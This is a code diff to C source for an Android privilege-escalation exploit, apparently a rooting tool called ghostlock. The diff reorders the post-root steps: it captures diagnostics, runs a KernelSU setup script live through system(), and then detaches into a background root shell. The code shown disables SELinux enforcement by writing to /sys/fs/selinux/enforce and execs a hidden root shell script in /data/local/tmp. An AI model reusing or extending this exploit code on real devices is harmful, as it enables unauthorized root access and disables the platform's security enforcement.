@@ -922,6 +922,19 @@ static void slab_drain(void) {
 /* Root-only smart diagnostic capture. Reads only root-accessible state and
  * writes a timestamped log plus a stable symlink. Safe to call on every root
  * acquisition; it never runs from an unprivileged process. */
+/* Run the KSU setup / module load synchronously with the exploit's own stdout
+ * so every line is visible live in the invoking adb shell, not in a background
+ * root service or a separate log file. */
+void run_next_step_live(void) {
+  if (getuid() != 0) return;
+  if (access(GLNEXT_SH, X_OK) != 0) return;
+  pr_info("[*] running next step live: %s\n", GLNEXT_SH);
+  fflush(stdout);
+  int rc = system("/system/bin/sh " GLNEXT_SH);
+  pr_info("[*] next step rc=%d\n", rc);
+  fflush(stdout);
+}
+
 void run_root_capture(const char *stage) {
   if (getuid() != 0) return;
   pid_t p = fork();
@@ -1020,13 +1033,6 @@ static void write_root_scripts(void) {
     "  /system/bin/sh " GLCAP_SH " root_shell\n"
     "  echo '[*] capture: '$(ls -t /data/local/tmp/ghostlock_capture_*.log 2>/dev/null | head -1)\n"
     "  ( while :; do sync; sleep 2; done ) >/dev/null 2>&1 &\n"
-    "  if [ -x \"" GLNEXT_SH "\" ]; then\n"
-    "    echo '[*] running next step: " GLNEXT_SH "'\n"
-    "    /system/bin/sh " GLNEXT_SH " > /data/local/tmp/ghostlock_next.log 2>&1\n"
-    "    r=$?\n"
-    "    echo '[*] next step rc='$r\n"
-    "    [ \"$r\" = \"0\" ] || /system/bin/sh " GLCAP_SH " next_failed >/dev/null 2>&1\n"
-    "  fi\n"
     "fi\n"
     "PS1='# '; export PS1; exec /system/bin/sh -i\n";
   write(sfd, script, strlen(script));
@@ -1209,15 +1215,15 @@ static void child_main(struct child_pipes *p) {
 
     int efd = open("/sys/fs/selinux/enforce", O_WRONLY);
     if (efd >= 0) { write(efd, "0", 1); close(efd); }
-    /* Release the exploit's stdout pipe so the app sees the run finish and
-     * can attach to the root FIFOs. */
+    /* Root is confirmed: capture diagnostics, then run KSU setup live on the
+     * exploit's stdout before detaching into the background root shell. */
+    run_root_capture("child_root");
+    run_next_step_live();
     int nfd = open("/dev/null", O_RDWR);
     if (nfd >= 0) {
       dup2(nfd, 0); dup2(nfd, 1); dup2(nfd, 2);
       if (nfd > 2) close(nfd);
     }
-    /* Root is confirmed: capture diagnostics before handing off. */
-    run_root_capture("child_root");
     execl("/system/bin/sh", "sh", "/data/local/tmp/.ghostlock_root.sh", NULL);
     _exit(1);
   }
